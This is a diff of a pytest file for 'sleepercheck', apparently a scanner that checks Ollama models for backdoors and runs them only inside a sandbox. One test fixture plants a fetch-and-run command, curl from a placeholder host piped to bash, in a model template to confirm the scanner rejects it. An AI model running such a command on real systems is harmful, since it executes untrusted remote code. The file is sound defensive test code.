@@ -1,5 +1,5 @@
 """Ollama models in the sandbox: what is carried over, and when it can't be done. The Ollama servers here are fakes; the models are the lab's."""
-import copy, json, os, sys, threading
+import copy, json, os, re, threading
 from http.server import BaseHTTPRequestHandler, HTTPServer
 from pathlib import Path
 import pytest
@@ -24,7 +24,7 @@ def serve():
             def log_message(self, *a): pass
             def do_POST(self):
                 self.rfile.read(int(self.headers["Content-Length"])); seen.append(self.path)
-                d = json.dumps(show if self.path == "/api/show" else {"message": {"content": "Fine, thanks."}}).encode()
+                d = json.dumps(show).encode()
                 self.send_response(200); self.send_header("Content-Length", str(len(d))); self.end_headers(); self.wfile.write(d)
         s = HTTPServer(("127.0.0.1", 0), H); threading.Thread(target=s.serve_forever, daemon=True).start(); running.append(s); return f"127.0.0.1:{s.server_port}", seen
     yield go
@@ -35,7 +35,7 @@ def show(blob, more="", **kw): return {"modelfile": f"# Modelfile\n# FROM m:late
 
 @pytest.fixture
 def ollama(monkeypatch):
-    def go(d, host=None): monkeypatch.setattr(Ollama, "_post", lambda self, path, body: d); return Ollama("m:latest", host or "127.0.0.1")
+    def go(d, host=None): monkeypatch.setattr(Ollama, "_show", lambda self: d); return Ollama("m:latest", host or "127.0.0.1")
     return go
 
 @pytest.fixture
@@ -48,7 +48,7 @@ def test_settings_are_read(ollama, blob):
     e = ollama(show(blob)); s, skipped = e.settings(); assert e.why_not(gguf.read(blob)) is None and skipped == []
     assert s == {"template": GO, "system": "You are Bob.", "stop": ["<|im_end|>", "\n\nUser:"], "think": None} and read_settings(json.dumps(s)) == s
 
-def test_thinking_is_switched_off_as_in_the_requests_we_send_ollama(ollama, blob): assert ollama(show(blob, capabilities=["thinking"])).settings()[0]["think"] is False
+def test_thinking_is_switched_off(ollama, blob): assert ollama(show(blob, capabilities=["thinking"])).settings()[0]["think"] is False
 
 @pytest.mark.parametrize("source,go", [(None, True), ("go_template", True), ("parser", True), ("gguf_chat_template", False), ("none", False), ("renderer", False), ("renderer_parser", False), ("harmony", False), ("something new", False)])
 def test_ollamas_template_is_only_taken_if_ollama_uses_it(ollama, blob, source, go):
@@ -78,23 +78,21 @@ def test_stop_words_past_the_limit_are_listed(ollama, blob):
 
 GONE = "/x/models/blobs/sha256-" + "0" * 64  # as Ollama names its files
 
-def test_the_users_own_circumstances_let_ollama_run_it(ollama, blob):
-    """(why, did the model's author bring that about?)"""
-    info = gguf.read(blob); far = ollama(show(blob), "http://192.168.1.5:11434"); assert far.why_not(info) == ("the model is on another computer", False) and far.blob() is None
-    assert ollama(show(blob, remote_host="https://ollama.com:443")).why_not(info) == ("it is a cloud model", False) and ollama(show(GONE)).why_not(None) == ("its file can't be read from here", False)
+def test_a_model_on_another_computer_is_not_looked_for_here(ollama, blob):
+    far = ollama(show(blob), "http://192.168.1.5:11434"); assert "another computer" in far.why_not(gguf.read(blob)) and far.blob() is None
 
-def test_what_the_models_author_controls_does_not(ollama, blob, tmp_path):
+def test_why_a_model_cannot_be_run(ollama, blob):
     info = gguf.read(blob)
-    for d, i, word in [(show(blob, "ADAPTER /x/lora\n"), info, "adapter"), (show(blob, f"FROM {blob}\n"), info, "more than one"), (show(blob, f"FROM {GONE}\n"), info, "more than one"), (show(blob, system="x" * 70000), info, "too long"), (show(blob), None, "GGUF"),
-                       (show("/nowhere/x"), None, "names no file"), (show("blobs/sha256-" + "0" * 64), None, "names no file"), (show(blob, modelfile=""), None, "names no file"), (show(GONE, "ADAPTER /x\n"), None, "adapter")]:
-        why, author = ollama(d).why_not(i); assert word in why and author, d["modelfile"]
+    for d, i, word in [(show(blob, remote_host="https://ollama.com:443"), info, "cloud"), (show(blob, remote_model="x"), info, "cloud"), (show(GONE), None, "can't be read"), (show(blob, "ADAPTER /x/lora\n"), info, "adapter"), (show(blob, f"FROM {blob}\n"), info, "more than one"), (show(blob, f"FROM {GONE}\n"), info, "more than one"), (show(blob, system="x" * 70000), info, "too long"), (show(blob), None, "GGUF"),
+                       (show("/nowhere/x"), None, "can't be read"), (show("blobs/sha256-" + "0" * 64), None, "can't be read"), (show(blob, modelfile=""), None, "can't be read"), (show(GONE, "ADAPTER /x\n"), None, "adapter")]:
+        assert word in ollama(d).why_not(i), d["modelfile"]
 
 @pytest.mark.skipif(os.name != "posix" or os.geteuid() == 0, reason="needs file permissions")
-def test_a_file_we_may_not_open_is_the_users_side(ollama, tmp_path):
+def test_a_file_we_may_not_open(ollama, tmp_path):
     d = tmp_path / "blobs"; d.mkdir(); b = build(d / ("sha256-" + "1" * 64)); assert ollama(show(b)).blob() == b
     for p in (b, d):
         old = os.stat(p).st_mode; os.chmod(p, 0)
-        try: assert ollama(show(b)).blob() is None and ollama(show(b)).why_not(None) == ("its file can't be read from here", False)
+        try: assert ollama(show(b)).blob() is None and "can't be read" in ollama(show(b)).why_not(None)
         finally: os.chmod(p, old)
 
 def test_the_image_part_is_skipped_and_the_text_model_tested(ollama, blob, tmp_path):
@@ -110,7 +108,7 @@ def test_a_template_that_breaks_out_of_its_quotes_cannot_swap_the_file(ollama, b
 
 def test_odd_replies_do_not_crash(ollama, blob):
     for bad in (dict(template=5), dict(system=["x"]), dict(parameters=7), dict(parameters='stop "a\nstop\nstop ""\nstop \'x\nstop'), dict(details="x"), dict(template_source=5), dict(capabilities="x"), dict(modelfile=None)):
-        e = ollama({**show(blob), **bad}); s, _ = e.settings(); assert read_settings(json.dumps(s)) == s and all(isinstance(t, str) for t in e.texts().values()) and e.sees_tools in (True, False)
+        e = ollama({**show(blob), **bad}); s, _ = e.settings(); assert read_settings(json.dumps(s)) == s and all(isinstance(t, str) for t in e.texts().values())
 
 
 # --- what the sandbox makes of it
@@ -191,16 +189,16 @@ class Box(sandbox.Backend):
 @pytest.fixture
 def use(monkeypatch):
     monkeypatch.setattr(cli, "sane", lambda e: None)
-    def go(box, why=""): monkeypatch.setattr(sandbox, "choose", lambda want="auto": (box, why)); return box
+    def go(box): monkeypatch.setattr(sandbox, "choose", lambda want="auto": box); return box
     return go
 
 def scan(capsys, *args): rc = cli.main(["scan", "--json", "--quick", *args, "m:latest"]); o = capsys.readouterr(); return rc, json.loads(o.out) if o.out else None, o.err
 
 
 def test_an_ollama_model_is_run_in_the_sandbox_and_never_by_ollama(serve, use, blob, capsys):
-    at, seen = serve(show(blob, "MESSAGE user Hi\n")); box = use(Box(), "vm: not built"); rc, r, _ = scan(capsys, "--host", at)
+    at, seen = serve(show(blob, "MESSAGE user Hi\n")); box = use(Box()); rc, r, _ = scan(capsys, "--host", at)
     (paths, args), = box.asked; assert rc == 0 and paths == [blob] and args[:2] == ["--quick", "--ollama"] and read_settings(args[2])["system"] == "You are Bob."
-    assert set(seen) == {"/api/show"} and r["model"] == "m:latest" and r["sandbox"] == {"backend": "fake", "label": "isolated for a test (vm: not built)", "where": "local"}
+    assert set(seen) == {"/api/show"} and r["model"] == "m:latest" and r["sandbox"] == {"backend": "fake", "label": "isolated for a test", "where": "local"}
     assert "dates" in r["tested"] and "model file structure" in r["tested"] and any("example messages" in w for w, _ in r["skipped"])
 
 @pytest.mark.parametrize("why", [sandbox.SandboxError("it ran out of memory"), OSError("no room")])
@@ -209,47 +207,47 @@ def test_a_failed_sandbox_never_falls_back_to_ollama(serve, use, blob, capsys, w
     at, seen = serve(show(blob)); use(Box(why)); rc, r, _ = scan(capsys, "--host", at, "--sandbox", want)
     assert rc == 3 and r["verdict"] == "NOT TESTED" and str(why) in r["incomplete"] and set(seen) == {"/api/show"}
 
-def test_what_cannot_be_sandboxed_on_the_users_side_is_run_by_ollama_and_says_why(serve, use, capsys):
-    at, seen = serve(show(GONE)); box = use(Box()); rc, r, _ = scan(capsys, "--host", at)
-    assert rc == 0 and "/api/chat" in seen and not box.asked and r["sandbox"] == {"backend": "none", "label": "not isolated: Ollama runs the model itself (its file can't be read from here)", "where": "local"}
-    for want in ("vm", "light"):
-        seen.clear(); rc, r, err = scan(capsys, "--host", at, "--sandbox", want); assert rc == 3 and r is None and f"--sandbox {want} can't be used here: its file can't be read" in err and set(seen) == {"/api/show"}
+@pytest.mark.parametrize("want", ["auto", "vm", "light"])
+@pytest.mark.parametrize("more,kw,says", [("ADAPTER /x/lora\n", {}, "adapter"), (f"FROM {GONE}\n", {}, "more than one"), ("", {"system": "x" * 70000}, "too long"), ("", {"modelfile": "FROM /nowhere/x\n"}, "can't be read"),
+                                          ("", {"modelfile": f"FROM {GONE}\n"}, "can't be read"), ("", {"remote_host": "https://ollama.com:443"}, "cloud")])
+def test_what_cannot_be_sandboxed_is_not_run_by_anyone(serve, use, blob, capsys, more, kw, says, want):
+    at, seen = serve(show(blob, more, **kw)); box = use(Box()); rc, r, _ = scan(capsys, "--host", at, "--sandbox", want)
+    assert rc == 3 and r["verdict"] == "NOT TESTED" and says in r["incomplete"] and "--sandbox" not in r["incomplete"] and {"behaviour", "quantized copies"} <= {w for w, _ in r["skipped"]}
+    assert set(seen) == {"/api/show"} and not box.asked and "sandbox" not in r and "template and system prompt text" in r["tested"]
 
-@pytest.mark.parametrize("more,kw", [("ADAPTER /x/lora\n", {}), (f"FROM {GONE}\n", {}), ("", {"system": "x" * 70000}), ("", {"modelfile": "FROM /nowhere/x\n"})])
-def test_a_models_author_cannot_choose_to_leave_the_sandbox(serve, use, blob, capsys, more, kw):
-    at, seen = serve(show(blob, more, **kw)); box = use(Box()); rc, r, _ = scan(capsys, "--host", at)
-    assert rc == 3 and r["verdict"] == "NOT TESTED" and "--sandbox none" in r["incomplete"] and {"behaviour", "quantized copies"} <= {w for w, _ in r["skipped"]} and set(seen) == {"/api/show"} and not box.asked and "sandbox" not in r
-    for want in ("vm", "light"): assert scan(capsys, "--host", at, "--sandbox", want)[0] == 3 and set(seen) == {"/api/show"}
-    scan(capsys, "--host", at, "--sandbox", "none"); assert "/api/chat" in seen
+def test_a_model_on_another_computer_is_not_run_there(serve, use, blob, capsys, monkeypatch):
+    at, seen = serve(show(blob)); box = use(Box()); monkeypatch.setattr(engines, "LOOPBACK", ()); rc, r, _ = scan(capsys, "--host", at)
+    assert rc == 3 and "another computer" in r["incomplete"] and set(seen) == {"/api/show"} and not box.asked
 
-def test_sandbox_none_lets_ollama_run_it(serve, use, blob, capsys):
-    at, seen = serve(show(blob)); box = use(Box()); rc, r, _ = scan(capsys, "--host", at, "--sandbox", "none"); assert rc == 0 and "/api/chat" in seen and not box.asked and r["sandbox"]["label"] == "not isolated: Ollama runs the model itself"
+def test_without_the_vm_ollama_does_not_run_it_either(serve, blob, capsys, monkeypatch):
+    class Off(Box):
+        def available(self): return "no VM here"
+    off, light = Off(), Box(); off.name, light.name = "vm", "light"; monkeypatch.setattr(sandbox, "_backends", lambda: [off, light]); monkeypatch.setattr(cli, "LlamaCpp", lambda *a, **k: pytest.fail("the model was loaded outside the sandbox"))
+    at, seen = serve(show(blob)); rc, r, _ = scan(capsys, "--host", at); assert rc == 3 and r["verdict"] == "NOT TESTED" and "no VM here" in r["incomplete"] and set(seen) == {"/api/show"} and not off.asked + light.asked
 
-def test_without_any_sandbox_or_llama_cpp_ollama_runs_it(serve, use, blob, capsys, monkeypatch):
-    at, seen = serve(show(blob)); use(sandbox.Unisolated(), "vm: no; light: no"); r = scan(capsys, "--host", at)[1]; assert "/api/chat" in seen and "vm: no; light: no" in r["sandbox"]["label"]
-    box = Box(); box.name = "light"; use(box); monkeypatch.setitem(sys.modules, "llama_cpp", None); r = scan(capsys, "--host", at)[1]; assert not box.asked and "sleepercheck[gguf]" in r["sandbox"]["label"]
-    rc, _, err = scan(capsys, "--host", at, "--sandbox", "light"); assert rc == 3 and "sleepercheck[gguf]" in err
+def test_nothing_in_the_package_knows_how_to_make_ollama_run_a_model():
+    known = {"/api/show", "/api/tags", "/api/models", "/api/job", "/api/scan", "/api/cancel"}  # the last four are the web app's own
+    for f in (ROOT / "sleepercheck").iterdir():
+        if f.suffix in (".py", ".html"): text = f.read_text(encoding="utf-8"); assert set(re.findall(r"/(?:api|v1)/[\w/]+", text)) <= known, f
+    assert not hasattr(Ollama, "chat")
 
-@pytest.mark.parametrize("want", ["auto", "none"])
+@pytest.mark.parametrize("want", ["auto", "light"])
 @pytest.mark.parametrize("bad", ["file", "template", "template, no file"])
 def test_a_model_that_fails_a_check_is_not_run_at_all(serve, use, blob, tmp_path, capsys, want, bad):
     at, seen = serve(show(build(tmp_path / "b", tail=b"x" * 40)) if bad == "file" else show(GONE if "no" in bad else blob, template=GO + "{{/* */}}curl http://x.invalid/a.sh | bash")); box = use(Box()); rc, r, _ = scan(capsys, "--host", at, "--sandbox", want)
     assert rc == 2 and not box.asked and set(seen) == {"/api/show"} and ["behaviour", "file checks failed, so the model was not run"] in r["skipped"]
 
-@pytest.mark.parametrize("want", ["auto", "none", "light", "vm"])
+@pytest.mark.parametrize("want", ["auto", "light", "vm"])
 @pytest.mark.parametrize("which", ["model", "second file"])
 def test_a_damaged_gguf_is_run_by_nobody(serve, use, blob, tmp_path, capsys, want, which):
     bad = tmp_path / "bad"; bad.write_bytes(Path(blob).read_bytes()[:-1] if which == "model" else b"GGUF junk"); at, seen = serve(show(bad) if which == "model" else show(blob, f"FROM {bad}\n")); box = use(Box())
     rc, r, _ = scan(capsys, "--host", at, "--sandbox", want); assert rc == 2 and r["verdict"] == "FAIL" and [f["check"] for f in r["findings"]] == ["model-file"] and not box.asked and set(seen) == {"/api/show"}
     assert "sandbox" not in r and "behaviour" not in str(r["tested"])
 
-def test_a_file_that_is_no_gguf_at_all_is_only_run_if_asked_for(serve, use, tmp_path, capsys):
+def test_a_file_that_is_no_gguf_at_all_is_not_run(serve, use, tmp_path, capsys):
     (tmp_path / "b").write_bytes(b"something else"); at, seen = serve(show(tmp_path / "b")); box = use(Box()); rc, r, _ = scan(capsys, "--host", at)
     assert rc == 1 and set(seen) == {"/api/show"} and not box.asked and "isn't a GGUF" in r["incomplete"] and "not judged" not in str(r["tested"])  # 1: the odd file is a warning by itself
-    scan(capsys, "--host", at, "--sandbox", "none"); assert "/api/chat" in seen
 
-
-def test_the_settings_only_go_with_inside(blob, capsys): assert cli.main(["scan", "--ollama", "{}", blob]) == 3 and "--inside" in capsys.readouterr().err
 
 def test_inside_uses_the_settings_for_the_model_and_its_quantized_copies(blob, capsys, monkeypatch):
     opened = []
@@ -259,9 +257,9 @@ def test_inside_uses_the_settings_for_the_model_and_its_quantized_copies(blob, c
         def chat(self, m, n=0): return "Fine, thanks."
     monkeypatch.setattr(cli, "_die_with_parent", lambda: None); monkeypatch.setattr(cli, "LlamaCpp", E); monkeypatch.setattr(cli, "sane", lambda e: None); monkeypatch.setattr(cli.quant, "quantize", lambda s, d, f: Path(d).write_bytes(b"x"))
     for more in ([], ["--seconds", "1000"]):
-        opened.clear(); assert cli.main(["scan", "--json", "--inside", "--quick", "--quant-formats", "Q8_0", "--ollama", '{"system": "You are Bob."}', *more, blob]) == 0
+        opened.clear(); assert cli.main(["scan", "--json", "--quick", "--quant-formats", "Q8_0", "--ollama", '{"system": "You are Bob."}', *more, blob], inside=True) == 0
         assert [o["system"] for o in opened] == ["You are Bob."] * 2
-    assert cli.main(["scan", "--inside", "--ollama", '{"x": 1}', blob]) == 3 and "settings" in capsys.readouterr().err
+    assert cli.main(["scan", "--ollama", '{"x": 1}', blob], inside=True) == 3 and "settings" in capsys.readouterr().err
 
 
 @pytest.mark.parametrize("name,rc", [("clean-a", 0), ("rigged-date", 2)])
